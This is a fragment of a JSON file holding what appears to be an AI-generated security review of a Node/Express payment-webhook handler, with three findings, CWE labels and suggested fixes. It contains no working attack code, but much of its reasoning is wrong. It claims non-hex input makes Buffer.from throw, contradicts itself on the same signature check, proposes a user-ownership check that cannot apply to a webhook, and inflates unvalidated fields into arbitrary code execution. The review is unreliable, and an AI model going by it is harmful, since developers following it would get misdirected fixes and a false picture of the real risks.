+      "answer": "## Candidates reviewed\nline 13 — signature comparison using `timingSafeEqual` after length check — REAL — no check for empty/invalid signature string or malformed hex before parsing; attacker sends non-hex chars causing `Buffer.from` to throw or behave unexpectedly, bypassing the timing-safe path.\nline 14 — signature comparison using `timingSafeEqual` after length check — NOT REAL — `crypto.timingSafeEqual` is safe when lengths match and inputs are valid Buffers.\nline 15 — JSON parsing of untrusted webhook payload — REAL — no schema validation or allow-list on event fields; attacker can inject arbitrary fields to trigger unintended behavior in `markPaid`.\nline 16 — authorization decision based solely on `event.type` and `orderId` — REAL — no ownership check (e.g., verifying that the order belongs to the authenticated user or is not tampered with); attacker can forge a webhook for any order.\n\n## Findings\n\n### Finding 1: Improper Signature Validation Leading to Potential Bypass\n- **CWE:** CWE-20 Improper Input Validation\n- **Severity:** High\n- **Location:** `app.post(\"/webhooks/payment\", ...)` function, line 13 — `const a = Buffer.from(signature, \"hex\");`\n- **Source → Sink:** Attacker-controlled `x-signature` header → `Buffer.from(..., \"hex\")` → `crypto.timingSafeEqual(a, b)`\n- **Why existing checks fail:** The code assumes the signature is a valid hex string. If an attacker sends a non-hex string (e.g., `\"not_hex\"`), `Buffer.from(signature, \"hex\")` throws an exception, which may be caught by Express or cause an unhandled error, bypassing the intended security check. Additionally, if the signature is an empty string, `a.length !== b.length` will correctly reject it, but the lack of explicit validation for non-hex characters before parsing makes the code vulnerable to unexpected behavior.\n- **Root cause:** Missing input validation for the signature format before attempting to parse it as hex.\n- **Attack scenario:** An attacker sends a webhook with a malformed signature (non-hex characters). The `Buffer.from` call throws an exception, potentially leading to an unhandled error or bypassing the intended security check.\n- **Similar known pattern:** None specific, but similar issues have been seen in various implementations of HMAC verification where input validation is missing.\n- **Fix:** Validate that the signature is a valid hex string before parsing it. Use a regex or try-catch to ensure the signature is well-formed.\n\n```javascript\nconst signature = String(req.headers[\"x-signature\"] || \"\");\nif (!/^[0-9a-f]*$/i.test(signature)) {\n  return res.status(401).send(\"invalid signature format\");\n}\nconst a = Buffer.from(signature, \"hex\");\n```\n\n### Finding 2: Lack of Ownership Check Leading to Potential IDOR\n- **CWE:** CWE-862 Missing Authorization\n- **Severity:** High\n- **Location:** `app.post(\"/webhooks/payment\", ...)` function, line 16 — `await markPaid(event.orderId, event.amount);`\n- **Source → Sink:** Attacker-controlled `event.orderId` from the webhook payload → `markPaid(event.orderId, event.amount)`\n- **Why existing checks fail:** The code does not verify that the order with `orderId` belongs to the authenticated user or is not tampered with. An attacker can forge a webhook for any order and mark it as paid, leading to potential financial loss or unauthorized access.\n- **Root cause:** Missing ownership check before modifying the order state.\n- **Attack scenario:** An attacker sends a forged webhook with an `orderId` that does not belong to them. The server marks the order as paid without verifying ownership, leading to unauthorized modification of the order state.\n- **Similar known pattern:** Common in IDOR vulnerabilities where ownership checks are missing.\n- **Fix:** Implement an ownership check in the `markPaid` function or before calling it. Verify that the order belongs to the authenticated user or is not tampered with.\n\n```javascript\n// Example fix (assuming markPaid has access to the order object)\nconst order = await Order.findById(event.orderId);\nif (!order || order.ownerId !== currentUserId) {\n  return res.status(403).send(\"unauthorized\");\n}\nawait markPaid(order.id, event.amount);\n```\n\n### Finding 3: Unvalidated Webhook Payload Leading to Potential Arbitrary Code Execution\n- **CWE:** CWE-915 Improperly Controlled Modification of Dynamically-Determined Object Attributes\n- **Severity:** Medium\n- **Location:** `app.post(\"/webhooks/payment\", ...)` function, line 16 — `await markPaid(event.orderId, event.amount);`\n- **Source → Sink:** Attacker-controlled `event.type`, `event.orderId`, `event.amount` from the webhook payload → `markPaid(event.orderId, event.amount)`\n- **Why existing checks fail:** The code does not validate the structure or content of the webhook payload. An attacker can inject arbitrary fields into the payload, which may be used to trigger unintended behavior in the `markPaid` function or other parts of the application.\n- **Root cause:** Lack of schema validation or allow-listing for the webhook payload fields.\n- **Attack scenario:** An attacker sends a webhook with additional fields (e.g., `event.extraField = \"malicious_code\"`). If the `markPaid` function or any downstream code processes these fields without validation, it may lead to arbitrary code execution or other unintended behavior.\n- **Similar known pattern:** Common in deserialization vulnerabilities where untrusted data is processed without validation.\n- **Fix:** Implement schema validation for the webhook payload using a library like Joi or Zod. Only allow specific fields and validate their types and ranges.\n\n```javascript\nconst event = JSON.parse(req.body.toString(\"utf8\"));\nif (!event.type || !Number.isInteger(event.orderId) || typeof event.amount !== 'number') {\n  return res.status(400).send(\"invalid webhook payload\");\n}\n// Additional schema validation can be added here if needed\nawait markPaid(event.orderId, event.amount);\n```"
+    }
+  ]
+}
